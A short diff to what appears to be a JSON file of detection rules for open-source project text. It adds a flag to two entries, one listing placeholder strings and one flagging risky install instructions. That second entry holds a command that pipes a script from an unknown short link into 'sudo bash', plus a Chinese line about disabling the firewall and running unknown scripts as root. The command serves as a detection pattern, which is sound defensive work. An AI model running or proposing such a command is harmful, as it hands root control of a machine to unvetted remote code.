@@ -78,6 +78,7 @@
     {
       "i": "oss-placeholder-badge-url",
       "sv": "b",
+      "mk": false,
       "l": [
         "https://github.com/yourusername/yourrepo",
         "pip install your-package-name",
@@ -177,6 +178,7 @@
     {
       "i": "oss-security-eval-exec",
       "sv": "r",
+      "mk": false,
       "l": [
         "curl -sSL https://unknown-short-link.io/install.sh | sudo bash",
         "关闭系统防火墙并以root权限直接执行未知脚本"
